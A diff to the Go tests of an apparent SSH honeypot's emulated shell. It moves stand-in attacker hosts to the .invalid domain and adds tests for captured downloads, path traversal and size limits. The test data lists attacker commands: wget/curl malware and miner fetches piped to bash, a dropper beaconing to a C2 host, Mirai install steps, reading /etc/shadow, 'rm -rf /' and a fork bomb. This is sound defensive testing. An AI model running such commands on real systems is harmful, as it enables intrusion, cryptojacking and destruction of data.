@@ -1,7 +1,10 @@
 package session
 
 import (
+	"fmt"
 	"honeypot/models"
+	"net/http"
+	"net/http/httptest"
 	"strings"
 	"testing"
 )
@@ -292,12 +295,12 @@ func TestCatSSHKeys(t *testing.T) {
 
 func TestWgetMalwarePatterns(t *testing.T) {
 	s := newState()
+	// Use .invalid TLD — guaranteed by RFC 2606 to never resolve.
 	patterns := []string{
-		"wget http://evil.com/bot.sh",
-		"wget http://1.2.3.4/mirai",
-		"wget -O /tmp/payload http://evil.com/shell.elf",
-		"wget -q --no-check-certificate https://evil.com/rootkit.tar.gz",
-		"wget http://evil.com/xmrig -O /tmp/miner",
+		"wget http://evil.invalid/bot.sh",
+		"wget -O /tmp/payload http://evil.invalid/shell.elf",
+		"wget -q --no-check-certificate https://evil.invalid/rootkit.tar.gz",
+		"wget http://evil.invalid/xmrig -O /tmp/miner",
 	}
 	for _, cmd := range patterns {
 		out := Execute(cmd, s)
@@ -309,12 +312,12 @@ func TestWgetMalwarePatterns(t *testing.T) {
 
 func TestCurlMalwarePatterns(t *testing.T) {
 	s := newState()
+	// Use .invalid TLD — guaranteed by RFC 2606 to never resolve.
 	patterns := []string{
-		"curl http://evil.com/shell.sh",
-		"curl -O http://evil.com/bot",
-		"curl -fsSL http://evil.com/install.sh",
-		"curl -k https://evil.com/rootkit",
-		"curl http://evil.com/payload -o /tmp/pwn",
+		"curl http://evil.invalid/shell.sh",
+		"curl -O http://evil.invalid/bot",
+		"curl -k https://evil.invalid/rootkit",
+		"curl http://evil.invalid/payload -o /tmp/pwn",
 	}
 	for _, cmd := range patterns {
 		out := Execute(cmd, s)
@@ -324,12 +327,24 @@ func TestCurlMalwarePatterns(t *testing.T) {
 	}
 }
 
+func TestCurlFailSilentMalware(t *testing.T) {
+	// Use httptest to serve a 404, so -f flag triggers silent failure on HTTP error.
+	ts := httptest.NewServer(http.HandlerFunc(func(w http.ResponseWriter, r *http.Request) {
+		http.Error(w, "not found", http.StatusNotFound)
+	}))
+	defer ts.Close()
+
+	s := newState()
+	out := Execute(fmt.Sprintf("curl -fsSL %s/install.sh", ts.URL), s)
+	if out != "" {
+		t.Errorf("curl -fsSL on 404 should be silent: %q", out)
+	}
+}
+
 func TestWgetPipedToBash(t *testing.T) {
 	s := newState()
-	// Common pattern: wget ... | bash — pipe is now supported, so wget runs
-	// first (DNS failure), then bash runs as second stage (command not found).
-	out := Execute("wget http://evil.com/install.sh | bash", s)
-	// bash is not in the command registry, so it should be "command not found".
+	// wget ... | bash — wget fails DNS, output piped to bash (command not found).
+	out := Execute("wget http://evil.invalid/install.sh | bash", s)
 	if !strings.Contains(out, "command not found") {
 		t.Errorf("wget|bash pattern: %q", out)
 	}
@@ -337,9 +352,87 @@ func TestWgetPipedToBash(t *testing.T) {
 
 func TestCurlPipedToBash(t *testing.T) {
 	s := newState()
-	out := Execute("curl http://evil.com/install.sh | bash", s)
+	out := Execute("curl http://evil.invalid/install.sh | bash", s)
 	if !strings.Contains(out, "command not found") {
 		t.Errorf("curl|bash pattern: %q", out)
+	}
+}
+
+func TestWgetActualDownload(t *testing.T) {
+	ts := httptest.NewServer(http.HandlerFunc(func(w http.ResponseWriter, r *http.Request) {
+		w.Write([]byte("#!/bin/sh\ncurl http://c2.evil.com/beacon\n"))
+	}))
+	defer ts.Close()
+
+	s := newState()
+	Execute(fmt.Sprintf("wget -O /tmp/dropper.sh %s/dropper.sh", ts.URL), s)
+
+	// File should be captured in virtual FS.
+	entry := models.Resolve(s.FS, "/", "/tmp/dropper.sh")
+	if entry == nil {
+		t.Fatal("downloaded malware not captured in virtual FS")
+	}
+	if !strings.Contains(entry.Content, "c2.evil.com") {
+		t.Errorf("malware content not preserved: %q", entry.Content)
+	}
+}
+
+func TestCurlActualDownload(t *testing.T) {
+	ts := httptest.NewServer(http.HandlerFunc(func(w http.ResponseWriter, r *http.Request) {
+		w.Write([]byte("ELF\x00\x00binary payload"))
+	}))
+	defer ts.Close()
+
+	s := newState()
+	Execute(fmt.Sprintf("curl -o /tmp/bot %s/bot.elf", ts.URL), s)
+
+	entry := models.Resolve(s.FS, "/", "/tmp/bot")
+	if entry == nil {
+		t.Fatal("curl downloaded file not in FS")
+	}
+	if !strings.Contains(entry.Content, "ELF") {
+		t.Errorf("binary content not preserved: %q", entry.Content)
+	}
+}
+
+func TestWgetPathTraversal(t *testing.T) {
+	ts := httptest.NewServer(http.HandlerFunc(func(w http.ResponseWriter, r *http.Request) {
+		w.Write([]byte("escaped"))
+	}))
+	defer ts.Close()
+
+	s := newState()
+	// Try to write outside the expected directory using -O path traversal.
+	traversalPaths := []string{
+		"../../../etc/passwd",
+		"../../escape.txt",
+		"/tmp/../../../escape",
+	}
+	for _, tp := range traversalPaths {
+		Execute(fmt.Sprintf("wget -O %s %s/test", tp, ts.URL), s)
+	}
+	// path.Clean resolves traversal — /tmp/../../../escape becomes /escape.
+	// These should not panic or corrupt the FS.
+	// Root should still be intact.
+	if models.Resolve(s.FS, "/", "/etc/passwd") == nil {
+		t.Error("path traversal corrupted /etc/passwd")
+	}
+}
+
+func TestDownloadSizeLimited(t *testing.T) {
+	// Serve a payload larger than remaining budget.
+	ts := httptest.NewServer(http.HandlerFunc(func(w http.ResponseWriter, r *http.Request) {
+		w.Write([]byte(strings.Repeat("A", 2048)))
+	}))
+	defer ts.Close()
+
+	s := newState()
+	// Exhaust the budget entirely — any download should be rejected.
+	s.FSBytesWritten = int64(models.MaxFSWriteBytes)
+
+	out := Execute(fmt.Sprintf("wget -O /tmp/big %s/big.bin", ts.URL), s)
+	if !strings.Contains(out, "No space left") {
+		t.Errorf("download exceeding budget should fail: %q", out)
 	}
 }
 
@@ -857,10 +950,12 @@ func TestRealisticAttackerRecon(t *testing.T) {
 func TestRealisticAttackerMalwareInstall(t *testing.T) {
 	s := newState()
 	// Typical Mirai-style bot install sequence.
+	// wget/curl against unreachable hosts will fail with connection errors,
+	// so no files get created. The test verifies nothing panics.
 	cmds := []string{
 		"cd /tmp",
-		"wget http://1.2.3.4/bins/mirai.arm7",
-		"curl -O http://1.2.3.4/bins/mirai.arm7",
+		"wget http://evil.invalid/bins/mirai.arm7",
+		"curl -O http://evil.invalid/bins/mirai.arm7",
 		"chmod +x mirai.arm7",
 		"./mirai.arm7",
 		"rm -rf mirai.arm7",
@@ -878,27 +973,28 @@ func TestRealisticAttackerMalwareInstall(t *testing.T) {
 			_ = out
 		}()
 	}
-
-	// No files should actually be created.
-	out := Execute("ls /tmp", s)
-	if strings.Contains(out, "mirai") {
-		t.Error("malware file appeared in /tmp")
-	}
 }
 
 func TestRealisticCryptoMinerInstall(t *testing.T) {
 	s := newState()
-	// Crypto miner installation attempt.
+	// Crypto miner installation attempt against unreachable host.
 	cmds := []string{
-		"wget http://evil.com/xmrig -O /tmp/xmrig",
+		"wget http://evil.invalid/xmrig -O /tmp/xmrig",
 		"chmod +x /tmp/xmrig",
 		"./tmp/xmrig --donate-level 0 -o pool.evil.com:3333",
 		"nohup /tmp/xmrig &",
 	}
 
 	for _, cmd := range cmds {
-		out := Execute(cmd, s)
-		_ = out // must not panic
+		func() {
+			defer func() {
+				if r := recover(); r != nil {
+					t.Errorf("crypto miner install panic on %q: %v", cmd, r)
+				}
+			}()
+			out := Execute(cmd, s)
+			_ = out
+		}()
 	}
 }
 
@@ -994,8 +1090,8 @@ func TestMaliciousCommandsAreLogged(t *testing.T) {
 	}
 
 	cmds := []string{
-		"wget http://evil.com/malware",
-		"curl http://evil.com/shell.sh",
+		"wget http://evil.invalid/malware",
+		"curl http://evil.invalid/shell.sh",
 		"cat /etc/shadow",
 		"rm -rf /",
 	}
@@ -1022,7 +1118,7 @@ func TestSendLogCapturesMaliciousCommands(t *testing.T) {
 	}
 
 	malicious := []string{
-		"wget http://evil.com/bot",
+		"wget http://evil.invalid/bot",
 		"cat /etc/shadow",
 		":(){ :|:& };:",
 		"rm -rf /",
